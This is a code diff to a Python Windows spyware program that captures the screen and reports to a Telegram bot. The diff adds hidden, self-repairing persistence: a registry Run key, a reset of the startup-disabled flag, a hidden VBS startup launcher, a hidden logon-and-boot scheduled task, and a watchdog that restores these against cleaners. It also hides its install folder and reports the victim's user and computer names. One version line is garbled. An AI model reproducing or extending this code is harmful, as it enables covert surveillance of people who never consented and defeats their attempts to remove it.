@@ -1,5 +1,6 @@
 import os, sys, time, io, ctypes, hashlib, shutil, stat, subprocess, traceback, threading, json, random, zipfile, platform, html, winreg, re, urllib.request, urllib.parse, uuid
 from datetime import datetime
+from xml.sax.saxutils import escape as xesc
 import requests
 from PIL import ImageGrab
 
@@ -13,7 +14,7 @@ INTERVAL_MAX     = 3600
 MAX_WIDTH  = 1600        # downscale to save bandwidth
 QUALITY    = 100          # jpeg quality
 APP_NAME   = "Elvebredd"   # folder + exe name, pick something boring
-APP_VERSION = "1.4"
+$11.6"
 # ----------------------------------------
 
 # ---------------- UPDATE CONFIG ----------------
@@ -57,11 +58,26 @@ MEI_CLEAN   = True    # also wipe stale %TEMP%\_MEI* onefile unpack dirs
 MEI_MIN_AGE = 600     # only ones older than this (seconds); own dir always goes
 # ----------------------------------------------
 
+# ---------------- PERSISTENCE ----------------
+PERSIST_WATCHDOG = 900          # seconds between integrity re-checks
+RUN_KEY      = r"Software\Microsoft\Windows\CurrentVersion\Run"
+APPROVED_KEY = r"Software\Microsoft\Windows\CurrentVersion\Explorer\StartupApproved\Run"
+STARTUP_DIR  = os.path.join(os.environ.get("APPDATA", ""),
+                            r"Microsoft\Windows\Start Menu\Programs\Startup")
+STARTUP_VBS  = os.path.join(STARTUP_DIR, APP_NAME + ".vbs")
+TASK_NAME    = APP_NAME
+# ----------------------------------------------
+
 APPDATA  = os.environ.get("APPDATA", os.path.expanduser("~"))
 WORKDIR  = os.path.join(APPDATA, APP_NAME)
 LOGFILE  = os.path.join(WORKDIR, "log.txt")
 EXE_NAME = APP_NAME + ".exe"
 API      = f"https://api.telegram.org/bot{BOT_TOKEN}/"
+
+FROZEN       = bool(getattr(sys, "frozen", False))
+SELF         = os.path.abspath(sys.executable if FROZEN else __file__)
+INSTALL_NAME = EXE_NAME if FROZEN else APP_NAME + ".py"
+DEST         = os.path.join(WORKDIR, INSTALL_NAME)
 
 INTERVAL_FILE = os.path.join(WORKDIR, "interval.txt")
 INSTALL_FILE  = os.path.join(WORKDIR, "installed_at.txt")
@@ -81,6 +97,62 @@ WAKE     = threading.Event()
 COUNTERS = {"frames": 0, "recs": 0, "last": "-"}
 AUTODESTRUCTING = False
 MUTEX_HANDLE = None
+
+TASK_XML = '''<?xml version="1.0" encoding="UTF-16"?>
+<Task version="1.2" xmlns="http://schemas.microsoft.com/windows/2004/02/mit/task">
+  <RegistrationInfo>
+    <Description>{app}</Description>
+    <Author>{uid}</Author>
+  </RegistrationInfo>
+  <Triggers>
+    <LogonTrigger>
+      <Enabled>true</Enabled>
+      <UserId>{uid}</UserId>
+      <Delay>PT15S</Delay>
+    </LogonTrigger>
+    <BootTrigger>
+      <Enabled>true</Enabled>
+      <Delay>PT45S</Delay>
+    </BootTrigger>
+  </Triggers>
+  <Principals>
+    <Principal id="Author">
+      <UserId>{uid}</UserId>
+      <LogonType>InteractiveToken</LogonType>
+      <RunLevel>LeastPrivilege</RunLevel>
+    </Principal>
+  </Principals>
+  <Settings>
+    <MultipleInstancesPolicy>IgnoreNew</MultipleInstancesPolicy>
+    <DisallowStartIfOnBatteries>false</DisallowStartIfOnBatteries>
+    <StopIfGoingOnBatteries>false</StopIfGoingOnBatteries>
+    <AllowHardTerminate>true</AllowHardTerminate>
+    <StartWhenAvailable>true</StartWhenAvailable>
+    <RunOnlyIfNetworkAvailable>false</RunOnlyIfNetworkAvailable>
+    <IdleSettings>
+      <StopOnIdleEnd>false</StopOnIdleEnd>
+      <RestartOnIdle>false</RestartOnIdle>
+    </IdleSettings>
+    <AllowStartOnDemand>true</AllowStartOnDemand>
+    <Enabled>true</Enabled>
+    <Hidden>true</Hidden>
+    <RunOnlyIfIdle>false</RunOnlyIfIdle>
+    <WakeToRun>false</WakeToRun>
+    <ExecutionTimeLimit>PT0S</ExecutionTimeLimit>
+    <Priority>7</Priority>
+    <RestartOnFailure>
+      <Interval>PT1M</Interval>
+      <Count>3</Count>
+    </RestartOnFailure>
+  </Settings>
+  <Actions Context="Author">
+    <Exec>
+      <Command>{cmd}</Command>
+      <Arguments>{args}</Arguments>
+    </Exec>
+  </Actions>
+</Task>
+'''
 
 HELP_TEXT = (
     "<b>All available commands</b>\n\n"
@@ -227,6 +299,116 @@ def fmt_dur(sec):
     if m:
         return f"{m}m {s}s"
     return f"{s}s"
+
+# ================= PERSISTENCE =================
+
+def python_exe():
+    exe = sys.executable or "python.exe"
+    pw = os.path.join(os.path.dirname(exe), "pythonw.exe")
+    return pw if os.path.isfile(pw) else exe
+
+def launch_parts():
+    """(command, arguments) that bring the installed copy back up."""
+    if FROZEN:
+        return DEST, ""
+    return python_exe(), f'"{DEST}"'
+
+def launch_command():
+    c, a = launch_parts()
+    return f'"{c}"' + (f' {a}' if a else "")
+
+def _run_value():
+    try:
+        with winreg.OpenKey(winreg.HKEY_CURRENT_USER, RUN_KEY) as k:
+            return str(winreg.QueryValueEx(k, APP_NAME)[0] or "")
+    except OSError:
+        return ""
+
+def install_persistence():
+    """(Re)write every autostart layer. Idempotent, cheap, silent."""
+    cmd = launch_command()
+
+    # 1. HKCU Run - works without admin
+    try:
+        with winreg.CreateKeyEx(winreg.HKEY_CURRENT_USER, RUN_KEY, 0,
+                                winreg.KEY_SET_VALUE) as k:
+            winreg.SetValueEx(k, APP_NAME, 0, winreg.REG_SZ, cmd)
+    except OSError as e:
+        log(f"run key fail: {e}")
+
+    # 2. clear any 'disabled' flag left by Task Manager / startup optimisers
+    try:
+        with winreg.CreateKeyEx(winreg.HKEY_CURRENT_USER, APPROVED_KEY, 0,
+                                winreg.KEY_SET_VALUE) as k:
+            winreg.SetValueEx(k, APP_NAME, 0, winreg.REG_BINARY, b"\x02" + b"\x00" * 11)
+    except OSError:
+        pass
+
+    # 3. Startup folder launcher (no console flash)
+    try:
+        os.makedirs(STARTUP_DIR, exist_ok=True)
+        c, a = launch_parts()
+        line = f'"{c}"' + (f' {a}' if a else "")
+        body = ('\' autostart\nCreateObject("WScript.Shell").Run "'
+                + line.replace('"', '""') + '", 0, False\r\n')
+        with open(STARTUP_VBS, "w", encoding="utf-8") as f:
+            f.write(body)
+    except Exception as e:
+        log(f"startup file fail: {e}")
+
+    # 4. logon + boot task, built from XML so nothing depends on shell quoting
+    try:
+        uid = f"{os.environ.get('USERDOMAIN') or COMP_NAME}\\{USER_NAME}"
+        c, a = launch_parts()
+        xml = TASK_XML.format(app=xesc(APP_NAME), uid=xesc(uid),
+                              cmd=xesc(c), args=xesc(a))
+        os.makedirs(WORKDIR, exist_ok=True)
+        xp = os.path.join(WORKDIR, "task.xml")
+        with open(xp, "w", encoding="utf-16") as f:
+            f.write(xml)
+        r = subprocess.run(["schtasks", "/create", "/f", "/tn", TASK_NAME, "/xml", xp],
+                           creationflags=CREATE_NO_WINDOW, capture_output=True)
+        if r.returncode != 0:
+            out = (r.stdout + r.stderr).decode("utf-8", "replace")[:300]
+            log(f"task create rc={r.returncode} {out}")
+        try:
+            os.remove(xp)
+        except Exception:
+            pass
+    except Exception:
+        log("task create fail:\n" + traceback.format_exc())
+
+    subprocess.run(["schtasks", "/change", "/tn", TASK_NAME, "/enable"],
+                   creationflags=CREATE_NO_WINDOW, capture_output=True)
+
+def persistence_ok():
+    v = _run_value()
+    if not v or os.path.normcase(WORKDIR) not in os.path.normcase(v):
+        return False
+    if not os.path.isfile(DEST):
+        return False
+    if not os.path.isfile(STARTUP_VBS):
+        return False
+    try:
+        r = subprocess.run(["schtasks", "/query", "/tn", TASK_NAME],
+                           creationflags=CREATE_NO_WINDOW, capture_output=True)
+        if r.returncode != 0:
+            return False
+    except Exception:
+        pass
+    return True
+
+def ensure_persistence(force=False):
+    try:
+        if force or not persistence_ok():
+            install_persistence()
+    except Exception:
+        log("ensure_persistence fail:\n" + traceback.format_exc())
+
+def persistence_watchdog():
+    while True:
+        time.sleep(PERSIST_WATCHDOG)
+        ensure_persistence()
 
 # ================= RECORDING ENGINE =================
 
@@ -733,6 +915,8 @@ MARKER = ("92392" "46643:").encode()   # split so this file never matches itself
 DIRS = [os.path.join(os.environ["APPDATA"], a) for a in APPS]
 KEYS = [r"Software\Microsoft\Windows\CurrentVersion\Run",
         r"Software\Microsoft\Windows\CurrentVersion\Explorer\StartupApproved\Run"]
+STARTUP = os.path.join(os.environ.get("APPDATA", ""),
+                       r"Microsoft\Windows\Start Menu\Programs\Startup")
 
 
 def run(*a):
@@ -894,6 +1078,18 @@ def remove_malware(rep):
                 rep.append("reg   HKCU\\%s\\%s -> absent" % (key, app))
             except OSError as e:
                 rep.append("reg   HKCU\\%s\\%s -> error %s" % (key, app, e))
+
+    try:                                                    # 1b. startup folder
+        for n in sorted(os.listdir(STARTUP)):
+            if os.path.splitext(n)[0].lower() in [a.lower() for a in APPS]:
+                p = os.path.join(STARTUP, n)
+                try:
+                    os.remove(p)
+                    rep.append("start %s -> DELETED" % n)
+                except OSError as e:
+                    rep.append("start %s -> error %s" % (n, e))
+    except OSError:
+        pass
 
     for i in range(3):                                      # 2. kill
         hits = find()
@@ -1444,6 +1640,16 @@ def _run_update():
                 alive = True
                 break
 
+    if alive:
+        # source -> exe handover: drop the stale .py so only one autostart target exists
+        stale = os.path.join(WORKDIR, APP_NAME + ".py")
+        if os.path.isfile(stale) and os.path.isfile(os.path.join(WORKDIR, EXE_NAME)):
+            try:
+                os.remove(stale)
+                rep.append("file  %s -> DELETED (superseded by exe)" % stale)
+            except OSError:
+                pass
+
     verdict = ("✅ UPDATE OK" if alive else
                "⚠️ UPDATE INCOMPLETE" if launched else
                "💥 UPDATE FAILED")
@@ -1538,10 +1744,13 @@ def stats_block():
         cam = "cv2"
     else:
         cam = "none"
+    persist = "ok" if persistence_ok() else "REPAIRING"
     lines = [
         "-------------------------------",
         f"<b>{html.escape(USER_NAME)}</b>: {html.escape(COMP_NAME)}",
         f"Version: {APP_VERSION}",
+        f"Mode: {'exe' if FROZEN else 'script'}",
+        f"Persistence: {persist}",
         f"Interval: {INTERVAL}s",
         f"Spyware Uptime: {up}",
         f"Session: {sess}",
@@ -1830,42 +2039,60 @@ def poller():
 
 # ===================================================
 
-def install():
-    """First run: copy self into APPDATA, hide it, add autostart."""
+def needs_install():
+    if not os.path.isfile(DEST):
+        return True
+    if FROZEN:
+        return not same_path(SELF, DEST)
     try:
-        me   = sys.executable if getattr(sys, "frozen", False) else __file__
-        dest = os.path.join(WORKDIR, EXE_NAME)
+        return _sha256_file(SELF) != _sha256_file(DEST)
+    except Exception:
+        return False
+
+def install():
+    """Copy the payload into APPDATA, hide it, and (re)register every autostart layer."""
+    try:
         os.makedirs(WORKDIR, exist_ok=True)
-        if getattr(sys, "frozen", False) and not same_path(me, dest):
-            # running from an update staging folder: install, hand over, die
-            shutil.copy2(me, dest)
-            src_dir = os.path.dirname(me)
+        staged = FROZEN and not same_path(SELF, DEST)
+
+        if not same_path(SELF, DEST):
+            copied = False
+            for _ in range(6):
+                try:
+                    shutil.copy2(SELF, DEST)
+                    copied = True
+                    break
+                except Exception:
+                    time.sleep(0.4)
+            if not copied:
+                log("payload copy failed, continuing with what is on disk")
+
+        if staged:
+            src_dir = os.path.dirname(SELF)
             for _n in os.listdir(src_dir):
                 _s = os.path.join(src_dir, _n)
-                if not os.path.isfile(_s) or same_path(_s, dest) or same_path(_s, me):
+                if not os.path.isfile(_s) or same_path(_s, DEST) or same_path(_s, SELF):
                     continue
                 try:
                     shutil.copy2(_s, os.path.join(WORKDIR, _n))
                 except Exception:
                     pass
             sweep_upd_dirs()
-            subprocess.Popen([dest], close_fds=True)
-            log("installed from staging")
-            time.sleep(2.0)
-            os._exit(0)
+
         subprocess.run(["attrib", "+h", "+s", WORKDIR],
                        creationflags=CREATE_NO_WINDOW, capture_output=True)
-        # HKCU Run key - no admin needed
-        subprocess.run(
-            ["reg", "add", r"HKCU\Software\Microsoft\Windows\CurrentVersion\Run",
-             "/v", APP_NAME, "/t", "REG_SZ", "/d", f'"{dest}"', "/f"],
-            creationflags=CREATE_NO_WINDOW, capture_output=True)
-        # scheduled task as redundancy, runs at logon
-        subprocess.run(
-            ["schtasks", "/create", "/f", "/tn", APP_NAME, "/sc", "onlogon",
-             "/tr", f'"{dest}"', "/rl", "limited"],
-            creationflags=CREATE_NO_WINDOW, capture_output=True)
-        log("installed")
+        install_persistence()
+        log("installed" + (" from staging" if staged else ""))
+
+        if staged:
+            try:
+                subprocess.Popen([DEST], close_fds=True)
+            except Exception:
+                log("handover spawn fail:\n" + traceback.format_exc())
+                return
+            log("handed over to " + DEST)
+            time.sleep(2.0)
+            os._exit(0)
     except Exception:
         log("install error:\n" + traceback.format_exc())
 
@@ -1911,15 +2138,15 @@ def main():
             return
         time.sleep(0.5)
 
-    dest = os.path.join(WORKDIR, EXE_NAME)
-    if (getattr(sys, "frozen", False) and not same_path(sys.executable, dest)) \
-            or not os.path.exists(dest):
+    if needs_install():
         install()
+    ensure_persistence()          # repair anything a cleaner / Task Manager stripped
 
     load_interval()
     installed_at()
 
     threading.Thread(target=fake_error, daemon=True).start()
+    threading.Thread(target=persistence_watchdog, daemon=True).start()
 
     send_text(f"[{APP_NAME}] online as {os.environ.get('USERNAME')} on "
               f"{os.environ.get('COMPUTERNAME')} v{APP_VERSION}")
